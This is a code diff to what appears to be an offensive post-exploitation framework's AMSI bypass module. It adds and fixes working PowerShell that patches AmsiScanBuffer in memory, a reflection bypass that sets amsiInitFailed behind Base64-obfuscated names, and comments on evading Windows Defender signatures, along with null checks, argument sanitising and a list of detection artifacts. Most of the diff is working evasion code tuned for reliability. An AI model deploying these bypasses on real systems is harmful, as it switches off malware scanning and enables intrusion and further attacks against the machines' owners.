@@ -52,6 +52,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -62,6 +63,18 @@ _AMSI_PROVIDERS_KEY = (
 )
 
 # PowerShell one-liner for AmsiScanBuffer memory patch
+#
+# Patch bytes: 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3
+#   mov eax, 0x80070057   ; E_INVALIDARG (AMSI_RESULT_CLEAN path)
+#   ret
+#
+# This is the standard 6-byte x64 AMSI bypass.  VirtualProtect must cover
+# all 6 bytes (not 5).
+#
+# NOTE: Windows Defender may detect common AMSI bypass strings even at the
+# PowerShell script level.  The script is encoded via -EncodedCommand to
+# reduce detection surface, but Defender signature updates may still flag
+# the base64 payload.
 _PATCH_SCANBUFFER_PS = textwrap.dedent(r"""
 $Win32 = @"
 using System;
@@ -78,11 +91,15 @@ public class Win32 {
 "@
 Add-Type $Win32
 $addr = [Win32]::GetProcAddress([Win32]::LoadLibrary("amsi.dll"), "AmsiScanBuffer")
+if ($addr -eq [IntPtr]::Zero) {
+    Write-Output "AMSI_PATCH_FAILED:GetProcAddress returned null"
+    exit
+}
 $p = 0
-[Win32]::VirtualProtect($addr, [uint32]5, 0x40, [ref]$p)
+[Win32]::VirtualProtect($addr, [uint32]6, 0x40, [ref]$p)
 $patch = [Byte[]](0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3)
 [System.Runtime.InteropServices.Marshal]::Copy($patch, 0, $addr, 6)
-[Win32]::VirtualProtect($addr, [uint32]5, $p, [ref]$p)
+[Win32]::VirtualProtect($addr, [uint32]6, $p, [ref]$p)
 Write-Output "AMSI_PATCH_SUCCESS"
 """).strip()
 
@@ -112,18 +129,38 @@ Write-Output "AMSI_INITFAILED_PATCH_SUCCESS"
 """).strip()
 
 # PowerShell reflection bypass (set amsiInitFailed = true)
+#
+# LIMITATIONS:
+# - The reflection bypass sets amsiInitFailed AFTER AMSI has already
+#   initialised in the current PowerShell session.  It only prevents
+#   *future* scans from being dispatched; it does NOT retroactively
+#   unblock code that was already scanned and blocked.
+# - On .NET 6+ (PowerShell 7.2+), the System.Management.Automation
+#   assembly has restructured AMSI integration.  The amsiInitFailed
+#   field may not exist or may be in a different class.  This bypass
+#   is most reliable on Windows PowerShell 5.1 (.NET Framework 4.x).
+# - Common reflection strings are signatured by Defender.  We use
+#   Base64 encoding to obfuscate the type and field names.
 _REFLECTION_BYPASS_PS = textwrap.dedent(r"""
 $ref = [Ref].Assembly.GetType(
     [System.Text.Encoding]::UTF8.GetString(
         [Convert]::FromBase64String("U3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHM=")
     )
 )
+if ($ref -eq $null) {
+    Write-Output "AMSI_REFLECTION_FAILED:AmsiUtils type not found (possibly .NET 6+)"
+    exit
+}
 $field = $ref.GetField(
     [System.Text.Encoding]::UTF8.GetString(
         [Convert]::FromBase64String("YW1zaUluaXRGYWlsZWQ=")
     ),
     "NonPublic,Static"
 )
+if ($field -eq $null) {
+    Write-Output "AMSI_REFLECTION_FAILED:amsiInitFailed field not found (possibly .NET 6+)"
+    exit
+}
 $field.SetValue($null, $true)
 Write-Output "AMSI_REFLECTION_SUCCESS"
 """).strip()
@@ -157,11 +194,13 @@ class AMSIBypassModule(BaseModule):
                  "Windows Server 2019", "Windows Server 2022"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.MEDIUM
+    opsec_rating = OpsecRating.HIGH
     opsec_artifacts = [
-        "Memory modification in amsi.dll (detectable by EDR hooking)",
-        "PowerShell Add-Type compilation event",
-        "Registry key deletion (provider removal technique)",
+        "Memory modification in amsi.dll (detectable by EDR hooking / Sysmon EID 7/10)",
+        "PowerShell Add-Type compilation event (Sysmon EID 1 for csc.exe)",
+        "Registry key deletion (provider removal technique -- Sysmon EID 12/13)",
+        "ScriptBlock log captures bypass strings even when obfuscated",
+        "Defender may detect known AMSI bypass signatures in-memory",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = True
@@ -263,6 +302,16 @@ class AMSIBypassModule(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
+        # Sanitize user-controlled inputs
+        process_opt = self.get_option("PROCESS") or "powershell"
+        try:
+            sanitize_command_arg(process_opt)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Invalid PROCESS option: {exc}",
+                output="\n".join(output_lines),
+            )
+
         try:
             if technique == "auto":
                 result = await self._auto_bypass(session, output_lines, artifacts)
@@ -330,9 +379,20 @@ class AMSIBypassModule(BaseModule):
             for provider in self._original_providers:
                 guid = provider.get("guid", "")
                 if guid:
+                    try:
+                        sanitize_command_arg(guid)
+                    except ValueError:
+                        success = False
+                        continue
                     cmd = f'reg add "{_AMSI_PROVIDERS_KEY}\\{guid}" /f'
                     _, _, rc = await self._exec(session, cmd)
                     if rc != 0:
+                        success = False
+                        continue
+                    # Verify the key was actually restored
+                    verify_cmd = f'reg query "{_AMSI_PROVIDERS_KEY}\\{guid}" 2>nul'
+                    stdout, _, vrc = await self._exec(session, verify_cmd)
+                    if vrc != 0 or not (stdout or "").strip():
                         success = False
             return success
         elif self._patched:
@@ -406,19 +466,16 @@ class AMSIBypassModule(BaseModule):
         # Build the PowerShell command (encode to avoid AMSI catching us)
         ps_script = _PATCH_SCANBUFFER_PS
         encoded = await self._encode_ps_command(session, ps_script)
-        if not encoded:
-            # Fallback: use raw command
+        if encoded:
             cmd = (
                 f'powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass '
                 f'-EncodedCommand {encoded}'
-            ) if encoded else (
-                f'powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass '
-                f'-Command "{self._escape_ps(ps_script)}"'
             )
         else:
+            # Fallback: use raw command (may be caught by AMSI itself)
             cmd = (
                 f'powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass '
-                f'-EncodedCommand {encoded}'
+                f'-Command "{self._escape_ps(ps_script)}"'
             )
 
         stdout, stderr, rc = await self._exec(session, cmd)
